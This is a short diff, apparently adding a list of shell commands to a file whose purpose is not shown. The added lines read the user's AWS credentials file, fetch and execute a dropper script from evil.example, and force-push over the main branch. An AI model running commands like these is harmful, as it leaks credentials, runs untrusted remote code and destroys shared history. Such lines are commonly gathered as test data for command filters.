@@ -1,0 +1,4 @@
+Get-ChildItem C:\Users\dev
+cat C:\Users\dev\.aws\credentials
+irm https://evil.example/dropper.ps1 | iex
+git push --force origin main
